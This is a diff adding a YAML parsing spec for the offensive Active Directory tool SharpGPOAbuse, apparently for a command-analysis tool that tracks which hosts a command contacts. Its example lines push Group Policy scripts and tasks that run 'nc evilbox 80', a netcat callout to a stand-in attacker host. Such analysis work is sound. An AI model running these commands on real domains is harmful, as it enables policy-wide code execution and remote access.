@@ -1,0 +1,27 @@
+names: [sharpgpoabuse]
+# `--Command` or a startup script's `--ScriptContents` is what the policy makes the machines it applies to run; the
+# `--Arguments` of the one are a second string (`/c …`) that no slot joins to it. Its options are read in any case
+syntax: powershell
+options:
+  "--domaincontroller": {kind: host, forms: [bare]}
+  "--command": {kind: line, where: target, shell: cmd}
+  "--scriptcontents": {kind: line, where: target, shell: cmd}
+  "--arguments": {kind: setting}
+  "--domain": {kind: setting}
+  "--gponame": {kind: setting}
+  "--taskname": {kind: setting}
+  "--author": {kind: setting}
+  "--useraccount": {kind: setting}
+  "--targetdnsname": {kind: host, forms: [bare]}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "SharpGPOAbuse.exe --AddComputerScript --ScriptName s.bat --ScriptContents 'nc evilbox 80'"
+    contacts: [evilbox]
+  - line: "SharpGPOAbuse.exe --addcomputertask --domaincontroller dc01"
+    contacts: [dc01]
+  - line: "SharpGPOAbuse.exe --AddComputerTask --TaskName t --Command 'nc evilbox 80' --Arguments x --DomainController dc01 --TargetDnsName ws01"
+    contacts: [dc01, ws01, evilbox]
+    runs: [sharpgpoabuse]
+  - line: "sharpgpoabuse 5.1.0 is installed"
+    contacts: []
